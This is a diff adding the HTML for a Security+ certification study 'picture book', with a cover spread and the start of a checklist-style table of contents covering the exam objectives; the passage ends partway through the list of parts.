@@ -1,0 +1,1369 @@
+<!doctype html><html><head><meta charset=utf8><meta name=viewport content="width=device-width,initial-scale=1,viewport-fit=cover"><style>:root{color-scheme:light;box-sizing:border-box;padding-top:env(safe-area-inset-top,0px);padding-bottom:env(safe-area-inset-bottom,0px)}html{scroll-padding-top:env(safe-area-inset-top,0px)}body{margin:0;padding:0;font:14px -apple-system,BlinkMacSystemFont,sans-serif;background:#fff;color:#000}img{max-width:100%}[hidden]:not([hidden=until-found i]){display:none!important}</style></head><body>
+<title>The Security+ Picture Book</title>
+<meta name="claude:viewport-fit-sides" content="cover">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Bricolage+Grotesque:opsz,wght@12..96,500;12..96,800&family=Literata:opsz,wght@7..72,400;7..72,600&family=JetBrains+Mono:wght@400;600&display=swap">
+<style>
+/* Layout: a bound book — one spread at a time, illustration plate left, text + terminal commands leaf right; chapter tabs on top */
+:root{
+  --paper:#EAF0F2; --leaf:#FAFCFC; --ink:#152430; --muted:#566874; --rule:#C6D2D6;
+  --cobalt:#2F5BEA; --marigold:#F0A630; --coral:#E25A3A; --mint:#2FA383; --plum:#7A4FC9;
+  --soft:#DCE6F7; --soft2:#FBEBD0; --soft3:#D3EEE5;
+  --term:#0F1B24; --termfg:#D7F5E6; --prompt:#7FE0B0;
+  --display:"Bricolage Grotesque",ui-sans-serif,system-ui,sans-serif;
+  --body:"Literata",Georgia,"Times New Roman",serif;
+  --mono:"JetBrains Mono",ui-monospace,Consolas,monospace;
+}
+@media (prefers-color-scheme: dark){:root:not([data-theme="light"]){
+  --paper:#0F161C; --leaf:#172129; --ink:#E6EDF1; --muted:#97A7B2; --rule:#2B3944;
+  --cobalt:#6E8FFF; --marigold:#F4B653; --coral:#F07A5C; --mint:#55C49E; --plum:#A98BEA;
+  --soft:#22314F; --soft2:#3B3020; --soft3:#1B3A31; --term:#070D12; --termfg:#D7F5E6; --prompt:#7FE0B0; color-scheme:dark }}
+:root[data-theme="dark"]{
+  --paper:#0F161C; --leaf:#172129; --ink:#E6EDF1; --muted:#97A7B2; --rule:#2B3944;
+  --cobalt:#6E8FFF; --marigold:#F4B653; --coral:#F07A5C; --mint:#55C49E; --plum:#A98BEA;
+  --soft:#22314F; --soft2:#3B3020; --soft3:#1B3A31; --term:#070D12; --termfg:#D7F5E6; --prompt:#7FE0B0; color-scheme:dark }
+
+*{box-sizing:border-box}
+body{background:var(--paper);color:var(--ink);font-family:var(--body);font-size:16px;line-height:1.6;
+  padding-left:max(16px,env(safe-area-inset-left,0px));padding-right:max(16px,env(safe-area-inset-right,0px));padding-block:20px 48px}
+.wrap{max-width:1200px;margin:0 auto;display:flex;flex-direction:column;gap:18px}
+nav.tabs{display:flex;flex-wrap:wrap;gap:6px}
+nav.tabs a{font-family:var(--display);font-weight:500;font-size:13px;text-decoration:none;color:var(--muted);
+  border:1.5px solid var(--rule);border-radius:999px;padding:5px 12px;background:var(--leaf)}
+nav.tabs a:hover{color:var(--ink);border-color:var(--ink)}
+nav.tabs a[aria-current="true"]{background:var(--ink);color:var(--leaf);border-color:var(--ink)}
+nav.tabs a:focus-visible,.pager button:focus-visible{outline:3px solid var(--cobalt);outline-offset:2px}
+.spread{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1.05fr);background:var(--leaf);
+  border:2px solid var(--ink);border-radius:6px;box-shadow:8px 8px 0 var(--ink);overflow:hidden}
+.js .spread:not(.on){display:none}
+.plate{background:var(--paper);border-right:2px solid var(--ink);padding:28px;display:flex;flex-direction:column;gap:14px;justify-content:center;min-width:0}
+.plate svg{width:100%;height:auto;display:block}
+.caption{font-family:var(--mono);font-size:12px;color:var(--muted)}
+.leaf{padding:32px 34px;display:flex;flex-direction:column;gap:14px;min-width:0}
+.eyebrow{font-family:var(--mono);font-size:12px;letter-spacing:.12em;text-transform:uppercase;color:var(--coral);font-weight:600}
+h1,h2{font-family:var(--display);font-weight:800;line-height:1.02;margin:0;text-wrap:balance;letter-spacing:-.02em}
+h1{font-size:clamp(40px,6vw,70px)} h2{font-size:clamp(28px,3.4vw,42px)}
+h3{font-family:var(--display);font-weight:800;font-size:17px;margin:6px 0 0}
+p{margin:0;max-width:64ch} .lede{font-size:18px}
+ol,ul{margin:0;padding-left:20px;display:flex;flex-direction:column;gap:6px;max-width:64ch}
+li::marker{color:var(--cobalt);font-family:var(--mono);font-weight:600}
+code,pre{font-family:var(--mono);font-size:13px}
+p code,li code,dd code{background:var(--soft);padding:1px 5px;border-radius:3px}
+pre{margin:0;background:var(--term);color:var(--termfg);padding:14px 16px;border-radius:4px;overflow-x:auto;line-height:1.5}
+pre .p{color:var(--prompt);font-weight:600} pre .c{color:#8FA3B0;font-style:italic}
+.cfg{display:flex;flex-direction:column;gap:4px}
+.cfg span.t{font-family:var(--mono);font-size:11px;letter-spacing:.1em;text-transform:uppercase;color:var(--muted)}
+.say{border:2px dashed var(--cobalt);border-radius:4px;padding:12px 14px;display:flex;flex-direction:column;gap:6px}
+.say b{font-family:var(--display);font-size:13px;letter-spacing:.06em;text-transform:uppercase;color:var(--cobalt)}
+.say p{font-style:italic}
+dl.terms{margin:0;display:grid;grid-template-columns:max-content minmax(0,1fr);gap:6px 14px}
+dl.terms dt{font-family:var(--mono);font-weight:600;font-size:13px;color:var(--plum)}
+dl.terms dd{margin:0;font-size:15px}
+.tbl{overflow-x:auto} table{border-collapse:collapse;font-family:var(--mono);font-size:12.5px;font-variant-numeric:tabular-nums}
+th,td{border:1px solid var(--rule);padding:4px 9px;text-align:left} th{background:var(--soft);font-weight:600}
+.pager{display:flex;justify-content:space-between;align-items:center;gap:10px}
+.pager button{font-family:var(--display);font-weight:800;font-size:15px;background:var(--leaf);color:var(--ink);
+  border:2px solid var(--ink);border-radius:4px;padding:8px 16px;cursor:pointer;box-shadow:3px 3px 0 var(--ink)}
+.pager button:active{transform:translate(2px,2px);box-shadow:1px 1px 0 var(--ink)}
+.pager button:disabled{opacity:.35;cursor:default}
+.folio{font-family:var(--mono);font-size:12px;color:var(--muted);font-variant-numeric:tabular-nums}
+svg text{font-family:var(--display);fill:var(--ink)}
+svg .lbl{font-size:13px;font-weight:800}
+svg .sm{font-size:10.5px;font-family:var(--mono);fill:var(--muted)}
+svg .on{fill:var(--leaf)}
+.k{stroke:var(--ink);stroke-width:2.2;stroke-linejoin:round;stroke-linecap:round}
+.nf{fill:none} .fp{fill:var(--leaf)} .fpa{fill:var(--paper)}
+.fc{fill:var(--cobalt)} .fm{fill:var(--marigold)} .fr{fill:var(--coral)} .fg{fill:var(--mint)} .fv{fill:var(--plum)}
+.s1{fill:var(--soft)} .s2{fill:var(--soft2)} .s3{fill:var(--soft3)} .fi{fill:var(--ink)}
+.dash{stroke-dasharray:6 6}
+.lc{stroke:var(--cobalt)} .lm{stroke:var(--marigold)} .lr{stroke:var(--coral)} .lg{stroke:var(--mint)} .lv{stroke:var(--plum)}
+@media (prefers-reduced-motion:no-preference){
+  .flow{stroke-dasharray:6 8;animation:march 1.2s linear infinite}
+  @keyframes march{to{stroke-dashoffset:-28}}
+  .js .spread.on .leaf{animation:turn .35s ease-out}
+  @keyframes turn{from{transform:translateX(10px);opacity:.6}to{transform:none;opacity:1}}
+}
+@media (max-width:860px){
+  .spread{grid-template-columns:minmax(0,1fr);box-shadow:5px 5px 0 var(--ink)}
+  .plate{border-right:0;border-bottom:2px solid var(--ink);padding:18px}
+  .leaf{padding:22px 18px}
+}
+</style>
+
+<svg width="0" height="0" style="position:absolute" aria-hidden="true">
+  <defs>
+    <g id="box"><rect x="-34" y="-24" width="68" height="46" rx="3" class="k fp"/><path d="M-22 28 h44 M0 22 v6" class="k nf"/><path d="M-24 -12 l8 6 l-8 6 M-10 4 h12" class="k nf lg"/></g>
+    <g id="srvr"><rect x="-26" y="-30" width="52" height="60" rx="3" class="k fv"/><path d="M-16 -16 h32 M-16 -2 h32 M-16 12 h32" class="nf" style="stroke:var(--leaf);stroke-width:2"/></g>
+    <g id="cloudp"><path d="M-40 14 a16 16 0 0 1 4 -30 a22 22 0 0 1 40 -6 a16 16 0 0 1 30 14 a14 14 0 0 1 -6 22z" class="k s1" transform="translate(0 8)"/></g>
+  </defs>
+</svg>
+
+<div class="wrap">
+<nav class="tabs" id="tabs" aria-label="Chapters"></nav>
+<style>
+.trap{border:2px dashed var(--coral);border-radius:4px;padding:12px 14px;display:flex;flex-direction:column;gap:6px}
+.trap b{font-family:var(--display);font-size:13px;letter-spacing:.06em;text-transform:uppercase;color:var(--coral)}
+.mem{background:var(--soft2);border-radius:4px;padding:10px 12px;font-size:15px}
+.mem b{font:600 11px var(--mono);letter-spacing:.1em;text-transform:uppercase;display:block}
+.dom{display:flex;flex-direction:column;gap:6px}
+.dom div{display:grid;grid-template-columns:minmax(0,1fr) 46px;gap:10px;align-items:center;font-size:14px}
+.dom i{display:block;height:10px;border-radius:999px;background:var(--cobalt);margin-top:3px}
+.dom span.w{font:600 13px var(--mono);text-align:right}
+.spread.wide{display:block}
+.wide-in{padding:32px 34px;display:flex;flex-direction:column;gap:16px}
+.quiz{list-style:none;padding:0;margin:0;display:grid;grid-template-columns:repeat(auto-fill,minmax(min(100%,420px),1fr));gap:14px;max-width:none}
+.quiz li{border:2px solid var(--ink);border-radius:6px;padding:14px 16px;display:flex;flex-direction:column;gap:8px;background:var(--leaf)}
+.quiz .q{font-weight:600}
+.quiz ol{list-style:upper-alpha;padding-left:24px;gap:2px;font-size:15px}
+.quiz details{border-top:1.5px solid var(--rule);padding-top:8px;font-size:14.5px}
+.quiz summary{cursor:pointer;font:600 12px var(--mono);letter-spacing:.08em;text-transform:uppercase;color:var(--cobalt)}
+.quiz summary:focus-visible{outline:3px solid var(--cobalt);outline-offset:2px}
+.quiz details p{margin-top:6px}
+.deep{display:grid;grid-template-columns:repeat(auto-fill,minmax(min(100%,400px),1fr));gap:16px}
+.cell{border:2px solid var(--ink);border-radius:6px;padding:16px 18px;display:flex;flex-direction:column;gap:10px;background:var(--leaf);min-width:0}
+.cell h3{font:800 17px/1.25 var(--display);margin:0}
+.cell ol,.cell ul{padding-left:22px;margin:0;display:flex;flex-direction:column;gap:4px}
+.cell table{font-size:14px}
+.cell.full{grid-column:1/-1}
+.scen{background:var(--soft2);border-radius:6px;padding:14px 16px;display:flex;flex-direction:column;gap:8px}
+.scen b.h{font:600 11px var(--mono);letter-spacing:.1em;text-transform:uppercase;color:var(--cobalt)}
+.note{font-size:13px;color:var(--muted)}
+@media (max-width:860px){.wide-in{padding:22px 18px}}
+</style>
+
+<!-- COVER -->
+<section class="spread" id="cover" data-name="Cover">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="A shield made of five layers labelled with the five Security+ domains, protecting a server, with a padlock in the centre">
+      <path d="M240 30 L400 80 V190 C400 280 320 330 240 356 C160 330 80 280 80 190 V80 Z" class="k fpa"/>
+      <path d="M240 56 L374 98 V190 C374 264 306 306 240 328 C174 306 106 264 106 190 V98 Z" class="k s1"/>
+      <path d="M240 84 L346 118 V190 C346 248 292 282 240 300 C188 282 134 248 134 190 V118 Z" class="k s2"/>
+      <rect x="196" y="160" width="88" height="70" rx="8" class="k fc"/>
+      <path d="M212 160 V136 a28 28 0 0 1 56 0 V160" class="k nf"/>
+      <circle cx="240" cy="190" r="9" class="k fm"/><path d="M240 199 V214" class="k nf"/>
+      <text x="240" y="50" text-anchor="middle" class="sm">governance &amp; risk</text>
+      <text x="240" y="78" text-anchor="middle" class="sm">architecture</text>
+      <text x="240" y="108" text-anchor="middle" class="sm">operations</text>
+      <text x="240" y="262" text-anchor="middle" class="sm">concepts: CIA · AAA · zero trust</text>
+      <text x="240" y="372" text-anchor="middle" class="sm">threats come from every direction</text>
+      <path d="M30 120 L84 140 M30 250 L86 240 M450 120 L396 140 M450 250 L394 240" class="k nf lr flow"/>
+    </svg>
+    <div class="caption">PLATE 0 — Security+ is defence in depth: concepts at the core, then architecture, operations and governance around it.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Certification picture book · CompTIA</div>
+    <h1>Security+</h1>
+    <p class="lede"><b>CompTIA Security+</b> is the most common entry-level cybersecurity certification. It is DoD 8140 approved and vendor-neutral. It tests whether you can secure a network, recognise attacks, respond to incidents and work within governance and risk frameworks.</p>
+    <p>Each spread covers one domain: the picture, key terms, a hands-on example and the classic exam trap. The Cybersecurity and Cryptography Picture Books go deeper.</p>
+    <div class="say"><b>Say it like a pro</b><p>"Apply least privilege, segment the network, patch by risk, log everything, and have a tested incident response plan."</p></div>
+    <p class="note">Version note (Nov 2026): <b>SY0-701</b> is still available (English retires 11 Jun 2027). The new <b>SY0-801</b> launches around 17 Nov 2026. Most content overlaps, and this book flags what's new. Check comptia.org before booking.</p>
+  </div>
+</section>
+
+<!-- TOC:BEGIN -->
+<style>
+.spread.toc{display:block}
+.toc-in{padding:32px 34px;display:flex;flex-direction:column;gap:22px}
+.toc-head{display:flex;flex-direction:column;gap:12px}
+.toc-how{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,220px),1fr));gap:10px;margin:4px 0 0;padding:0;list-style:none;counter-reset:how;max-width:none}
+.toc-how li{border:2px solid var(--ink);border-radius:6px;padding:10px 12px;background:var(--paper);font-size:14px;counter-increment:how}
+.toc-how li::before{content:"STEP " counter(how);display:block;font:600 11px var(--mono);letter-spacing:.1em;color:var(--coral)}
+.toc-stages{display:grid;grid-template-columns:repeat(4,minmax(0,1fr));gap:10px}
+.toc-stage{position:relative;display:flex;flex-direction:column;gap:2px;text-align:left;font:inherit;color:inherit;background:var(--leaf);border:2px solid var(--ink);border-radius:6px;padding:10px 12px 10px 16px;cursor:pointer;box-shadow:3px 3px 0 var(--ink)}
+.toc-stage:hover{transform:translate(1px,1px);box-shadow:2px 2px 0 var(--ink)}
+.toc-stage:focus-visible,.toc-parts a:focus-visible,.toc-reset:focus-visible{outline:3px solid var(--cobalt);outline-offset:2px}
+.toc-stage::before{content:"";position:absolute;left:0;top:0;bottom:0;width:7px;border-radius:4px 0 0 4px;background:var(--lv)}
+.toc-stage b{font:800 16px var(--display)} .toc-stage small{font:600 11px var(--mono);letter-spacing:.06em;color:var(--muted);text-transform:uppercase} .toc-stage span{font-size:13px;color:var(--muted);line-height:1.35}
+.lv-Foundations{--lv:var(--mint)} .lv-Core{--lv:var(--cobalt)} .lv-Advanced{--lv:var(--marigold)} .lv-Mastery{--lv:var(--plum)}
+.toc-progress{display:flex;align-items:center;gap:12px;flex-wrap:wrap;font:600 12px var(--mono);color:var(--muted)}
+.toc-progress .bar{flex:1 1 200px;height:12px;border:2px solid var(--ink);border-radius:999px;overflow:hidden;background:var(--paper)}
+.toc-progress .bar i{display:block;height:100%;width:0;background:var(--mint);transition:width .3s}
+.toc-reset{font:600 12px var(--mono);background:none;color:var(--muted);border:1.5px solid var(--rule);border-radius:999px;padding:3px 10px;cursor:pointer}
+.toc-parts{list-style:none;margin:0;padding:0;display:grid;grid-template-columns:repeat(auto-fill,minmax(min(100%,340px),1fr));gap:16px;max-width:none}
+.toc-part{position:relative;border:2px solid var(--ink);border-radius:6px;background:var(--leaf);padding:16px 16px 16px 22px;display:flex;flex-direction:column;gap:9px;scroll-margin-top:16px}
+.toc-part::before{content:"";position:absolute;left:0;top:0;bottom:0;width:8px;border-radius:4px 0 0 4px;background:var(--lv)}
+.toc-part .top{display:flex;gap:8px;align-items:center;flex-wrap:wrap;font:600 11px var(--mono);letter-spacing:.08em;text-transform:uppercase}
+.toc-part .pn{color:var(--ink)} .toc-part .lvn{color:var(--muted)} .toc-part .tag{background:var(--ink);color:var(--leaf);border-radius:3px;padding:1px 6px}
+.toc-part .cnt{margin-left:auto;color:var(--muted);font-variant-numeric:tabular-nums}
+.toc-part h3{font-size:20px;line-height:1.15;margin:0}
+.toc-part .why{font-size:14.5px;color:var(--muted)}
+.toc-part .inbook{display:flex;flex-wrap:wrap;gap:6px;align-items:center;font:600 11px var(--mono);color:var(--muted);text-transform:uppercase;letter-spacing:.06em}
+.toc-part .inbook a{font:500 13px var(--display);letter-spacing:0;text-transform:none;color:var(--cobalt);border:1.5px solid var(--cobalt);border-radius:999px;padding:1px 9px;text-decoration:none}
+.toc-part .inbook a:hover{background:var(--cobalt);color:var(--leaf)}
+.toc-part .beyond{font:500 12px var(--mono);color:var(--muted);text-transform:none;letter-spacing:0}
+.toc-part ul.topics{list-style:none;padding:0;gap:4px;max-width:none}
+.toc-part ul.topics label{display:grid;grid-template-columns:20px minmax(0,1fr);gap:8px;align-items:start;font-size:14.5px;line-height:1.45;cursor:pointer;padding:3px 4px;border-radius:4px}
+.toc-part ul.topics label:hover{background:var(--paper)}
+.toc-part ul.topics input{margin:3px 0 0;width:16px;height:16px;accent-color:var(--mint)}
+.toc-part ul.topics input:checked+span{color:var(--muted)} .toc-part ul.topics input:checked+span b{text-decoration:line-through;text-decoration-color:var(--mint);text-decoration-thickness:2px}
+.toc-part ul.topics b{font-family:var(--display)}
+.toc-part .chk,.toc-part .lab{font-size:14px;border-radius:4px;padding:8px 10px}
+.toc-part .chk{background:var(--soft3)} .toc-part .lab{background:var(--soft2)}
+.toc-part .chk b,.toc-part .lab b{display:block;font:600 11px var(--mono);letter-spacing:.1em;text-transform:uppercase}
+.toc-foot{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,300px),1fr));gap:16px}
+.toc-foot>div{border:2px dashed var(--cobalt);border-radius:6px;padding:14px 16px;display:flex;flex-direction:column;gap:8px}
+.toc-foot b.h{font:800 13px var(--display);letter-spacing:.06em;text-transform:uppercase;color:var(--cobalt)}
+.toc-foot ul{gap:4px}.toc-foot a{color:var(--cobalt)}
+@media (max-width:860px){.toc-in{padding:22px 18px}.toc-stages{grid-template-columns:repeat(2,minmax(0,1fr))}}
+</style>
+<section class="spread toc" id="contents" data-name="Contents" data-toc="1">
+<div class="toc-in">
+<div class="toc-head">
+<div class="eyebrow">Table of contents &middot; the mastery map</div>
+<h2>Master Security+ (SY0-701 / SY0-801): every objective as a checklist</h2>
+<p class="lede">Fifteen parts: a foundations stage, every objective grouped into learnable parts across the five domains, and a final exam-readiness stage. Tick a topic when you can explain it in plain words, give a real example, and pick it out of a scenario question.</p>
+<ol class="toc-how">
+<li>Work through the parts in order. Each one builds on the one before it.</li>
+<li>Read the <b>why</b> line first, then open the linked chapter in this book for the picture.</li>
+<li>Tick a topic only when you can explain it out loud, without notes, to a friend.</li>
+<li>Before moving on, pass the <b>mastery check</b> and do the <b>hands-on</b> task.</li>
+</ol>
+<p>SY0-801 weights: Concepts 16% · Threats, vulnerabilities &amp; attacks 24% · Architecture 19% · Operations 27% · Programme management 14%. (SY0-701: 12 · 22 · 18 · 28 · 20.)</p>
+</div>
+<div class="toc-stages" role="list">
+<button type="button" role="listitem" class="toc-stage lv-Foundations" data-stage="Foundations"><small>Part 1</small><b>Foundations</b><span>Know the words and the moving parts</span></button>
+<button type="button" role="listitem" class="toc-stage lv-Core" data-stage="Core"><small>Parts 2&ndash;14</small><b>Core</b><span>Do the everyday work without help</span></button>
+<button type="button" role="listitem" class="toc-stage lv-Mastery" data-stage="Mastery"><small>Part 15</small><b>Mastery</b><span>Design, troubleshoot and teach it</span></button>
+</div>
+<div class="toc-progress"><div class="bar" role="presentation"><i></i></div><span class="n">0 of 97 topics mastered</span><button type="button" class="toc-reset">reset ticks</button></div>
+<ol class="toc-parts">
+<li class="toc-part lv-Foundations" id="part-1">
+<div class="top"><span class="pn">Part 1</span><span class="lvn">Foundations</span><span class="tag">Prerequisite</span><span class="cnt">0/5</span></div>
+<h3>Networking and IT you need first</h3>
+<p class="why">Security+ assumes Network+ and A+ level knowledge.</p>
+<div class="inbook">In this book <a href="#exam" data-goto="exam">Ch 1 &middot; The Exam</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="1.1"><span><b>Ports and protocols</b> &mdash; 22 SSH, 25 SMTP, 53 DNS, 80/443 HTTP(S), 389/636 LDAP(S), 3389 RDP and more</span></label></li>
+<li><label><input type="checkbox" data-k="1.2"><span><b>OSI and TCP/IP</b> &mdash; where each attack and control lives</span></label></li>
+<li><label><input type="checkbox" data-k="1.3"><span><b>Network devices</b> &mdash; routers, switches, firewalls, APs, proxies</span></label></li>
+<li><label><input type="checkbox" data-k="1.4"><span><b>Operating systems</b> &mdash; Windows, Linux and mobile basics, permissions, logs</span></label></li>
+<li><label><input type="checkbox" data-k="1.5"><span><b>Exam format</b> &mdash; PBQs, qualifiers (BEST, FIRST), timing</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Name the port and secure alternative for ten common protocols from memory.</p>
+<p class="lab"><b>Hands-on</b>Capture a web login in Wireshark over HTTP and HTTPS and compare what you can see.</p>
+</li>
+<li class="toc-part lv-Core" id="part-2">
+<div class="top"><span class="pn">Part 2</span><span class="lvn">Core</span><span class="tag">Domain 1</span><span class="cnt">0/7</span></div>
+<h3>Controls and fundamental concepts</h3>
+<p class="why">Every question is ultimately about choosing the right control.</p>
+<div class="inbook">In this book <a href="#concepts" data-goto="concepts">Ch 2 &middot; General Security Concepts</a><a href="#concepts-dd" data-goto="concepts-dd">Ch 3 &middot; Deep Dive: Concepts &amp; Crypto</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="2.1"><span><b>Control categories</b> &mdash; technical, managerial, operational, physical</span></label></li>
+<li><label><input type="checkbox" data-k="2.2"><span><b>Control types</b> &mdash; preventive, deterrent, detective, corrective, compensating, directive</span></label></li>
+<li><label><input type="checkbox" data-k="2.3"><span><b>CIA and non-repudiation</b> &mdash; and examples of each</span></label></li>
+<li><label><input type="checkbox" data-k="2.4"><span><b>AAA</b> &mdash; authenticating people and systems, authorisation models</span></label></li>
+<li><label><input type="checkbox" data-k="2.5"><span><b>Gap analysis</b> &mdash; current vs target state</span></label></li>
+<li><label><input type="checkbox" data-k="2.6"><span><b>Physical security</b> &mdash; bollards, vestibules, guards, sensors, lighting, badges</span></label></li>
+<li><label><input type="checkbox" data-k="2.7"><span><b>Deception</b> &mdash; honeypots, honeynets, honeyfiles, honeytokens</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Classify 10 example controls by both category and type.</p>
+<p class="lab"><b>Hands-on</b>Audit your home or office for one control of each type and write them down.</p>
+</li>
+<li class="toc-part lv-Core" id="part-3">
+<div class="top"><span class="pn">Part 3</span><span class="lvn">Core</span><span class="tag">Domain 1</span><span class="cnt">0/5</span></div>
+<h3>Zero trust and change management</h3>
+<p class="why">Zero trust is the modern architecture; change management keeps systems stable.</p>
+<div class="inbook">In this book <a href="#concepts" data-goto="concepts">Ch 2 &middot; General Security Concepts</a><a href="#concepts-dd" data-goto="concepts-dd">Ch 3 &middot; Deep Dive: Concepts &amp; Crypto</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="3.1"><span><b>Zero trust control plane</b> &mdash; adaptive identity, threat scope reduction, policy engine and administrator</span></label></li>
+<li><label><input type="checkbox" data-k="3.2"><span><b>Zero trust data plane</b> &mdash; implicit trust zones, subject/system, policy enforcement point</span></label></li>
+<li><label><input type="checkbox" data-k="3.3"><span><b>Change process</b> &mdash; approval, owners, stakeholders, impact analysis, test results, backout plans</span></label></li>
+<li><label><input type="checkbox" data-k="3.4"><span><b>Change constraints</b> &mdash; maintenance windows, SOPs, allow/deny lists, restricted activities, downtime, legacy apps, dependencies</span></label></li>
+<li><label><input type="checkbox" data-k="3.5"><span><b>Documentation</b> &mdash; updating diagrams and policies; version control</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Explain how a PEP and policy engine work together on a single login request.</p>
+<p class="lab"><b>Hands-on</b>Write a one-page change request with a backout plan for a firewall rule change.</p>
+</li>
+<li class="toc-part lv-Core" id="part-4">
+<div class="top"><span class="pn">Part 4</span><span class="lvn">Core</span><span class="tag">Domain 1</span><span class="cnt">0/7</span></div>
+<h3>Cryptographic solutions</h3>
+<p class="why">Crypto underpins confidentiality, integrity and trust.</p>
+<div class="inbook">In this book <a href="#concepts" data-goto="concepts">Ch 2 &middot; General Security Concepts</a><a href="#concepts-dd" data-goto="concepts-dd">Ch 3 &middot; Deep Dive: Concepts &amp; Crypto</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="4.1"><span><b>Symmetric vs asymmetric</b> &mdash; AES vs RSA/ECC, key exchange, key length</span></label></li>
+<li><label><input type="checkbox" data-k="4.2"><span><b>Hashing</b> &mdash; SHA-2/SHA-3, salting, key stretching (PBKDF2, bcrypt)</span></label></li>
+<li><label><input type="checkbox" data-k="4.3"><span><b>Digital signatures</b> &mdash; integrity, authentication, non-repudiation</span></label></li>
+<li><label><input type="checkbox" data-k="4.4"><span><b>PKI</b> &mdash; CAs, CSRs, CRL vs OCSP, wildcard and SAN certs, self-signed, root of trust</span></label></li>
+<li><label><input type="checkbox" data-k="4.5"><span><b>Key protection</b> &mdash; TPM, HSM, KMS, secure enclave, key escrow</span></label></li>
+<li><label><input type="checkbox" data-k="4.6"><span><b>Obfuscation</b> &mdash; steganography, tokenisation, data masking</span></label></li>
+<li><label><input type="checkbox" data-k="4.7"><span><b>Blockchain and open public ledgers</b> &mdash; basic concept</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Say which key (whose, public or private) is used to encrypt, decrypt, sign and verify.</p>
+<p class="lab"><b>Hands-on</b>Create a CSR with openssl, sign it with a lab CA, and inspect the certificate.</p>
+</li>
+<li class="toc-part lv-Core" id="part-5">
+<div class="top"><span class="pn">Part 5</span><span class="lvn">Core</span><span class="tag">Domain 2</span><span class="cnt">0/7</span></div>
+<h3>Threat actors and vectors</h3>
+<p class="why">Knowing who attacks and how tells you where to defend.</p>
+<div class="inbook">In this book <a href="#threats" data-goto="threats">Ch 4 &middot; Threats &amp; Attacks</a><a href="#threats-dd" data-goto="threats-dd">Ch 5 &middot; Deep Dive: Threats &amp; Attacks</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="5.1"><span><b>Actors</b> &mdash; nation-state, unskilled, hacktivist, insider, organised crime, shadow IT</span></label></li>
+<li><label><input type="checkbox" data-k="5.2"><span><b>Attributes</b> &mdash; internal/external, resources, sophistication</span></label></li>
+<li><label><input type="checkbox" data-k="5.3"><span><b>Motivations</b> &mdash; data theft, espionage, disruption, financial gain, revenge, ethical</span></label></li>
+<li><label><input type="checkbox" data-k="5.4"><span><b>Message-based vectors</b> &mdash; email, SMS, IM; images and files</span></label></li>
+<li><label><input type="checkbox" data-k="5.5"><span><b>Other vectors</b> &mdash; voice, removable media, vulnerable software, unsupported systems, unsecure networks, open ports, default credentials, supply chain</span></label></li>
+<li><label><input type="checkbox" data-k="5.6"><span><b>Human vectors</b> &mdash; phishing, vishing, smishing, BEC, pretexting, impersonation, watering hole, brand impersonation, typosquatting, misinformation</span></label></li>
+<li><label><input type="checkbox" data-k="5.7"><span><b>AI-enabled threats</b> &mdash; deepfakes, AI-assisted phishing, prompt injection (801)</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>For five scenarios, name the actor, motive and vector.</p>
+<p class="lab"><b>Hands-on</b>Analyse the headers of a real phishing email (SPF, DKIM, DMARC results, Reply-To).</p>
+</li>
+<li class="toc-part lv-Core" id="part-6">
+<div class="top"><span class="pn">Part 6</span><span class="lvn">Core</span><span class="tag">Domain 2</span><span class="cnt">0/8</span></div>
+<h3>Vulnerabilities</h3>
+<p class="why">Every attack exploits a weakness. Learn the weaknesses first.</p>
+<div class="inbook">In this book <a href="#threats" data-goto="threats">Ch 4 &middot; Threats &amp; Attacks</a><a href="#threats-dd" data-goto="threats-dd">Ch 5 &middot; Deep Dive: Threats &amp; Attacks</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="6.1"><span><b>Application</b> &mdash; memory injection, buffer overflow, race conditions (TOCTOU), malicious updates</span></label></li>
+<li><label><input type="checkbox" data-k="6.2"><span><b>Web</b> &mdash; SQL injection, XSS</span></label></li>
+<li><label><input type="checkbox" data-k="6.3"><span><b>OS and hardware</b> &mdash; firmware, end-of-life, legacy</span></label></li>
+<li><label><input type="checkbox" data-k="6.4"><span><b>Virtualisation</b> &mdash; VM escape, resource reuse</span></label></li>
+<li><label><input type="checkbox" data-k="6.5"><span><b>Cloud</b> &mdash; misconfiguration, exposed storage</span></label></li>
+<li><label><input type="checkbox" data-k="6.6"><span><b>Supply chain</b> &mdash; service, hardware and software providers</span></label></li>
+<li><label><input type="checkbox" data-k="6.7"><span><b>Mobile</b> &mdash; side loading, jailbreaking</span></label></li>
+<li><label><input type="checkbox" data-k="6.8"><span><b>Zero-day</b> &mdash; and why defence in depth matters</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Match ten vulnerabilities to the best mitigation for each.</p>
+<p class="lab"><b>Hands-on</b>Exploit SQLi and XSS on DVWA or Juice Shop in a lab, then fix the code.</p>
+</li>
+<li class="toc-part lv-Core" id="part-7">
+<div class="top"><span class="pn">Part 7</span><span class="lvn">Core</span><span class="tag">Domain 2</span><span class="cnt">0/7</span></div>
+<h3>Indicators of attack and mitigations</h3>
+<p class="why">PBQs show you evidence and ask what is happening.</p>
+<div class="inbook">In this book <a href="#threats" data-goto="threats">Ch 4 &middot; Threats &amp; Attacks</a><a href="#threats-dd" data-goto="threats-dd">Ch 5 &middot; Deep Dive: Threats &amp; Attacks</a></div>
+<ul class="topics">
+<li><label><input type="checkbox" data-k="7.1"><span><b>Malware</b> &mdash; ransomware, trojan, worm, spyware, bloatware, virus, keylogger, logic bomb, rootkit</span></label></li>
+<li><label><input type="checkbox" data-k="7.2"><span><b>Physical attacks</b> &mdash; brute force, RFID cloning, environmental</span></label></li>
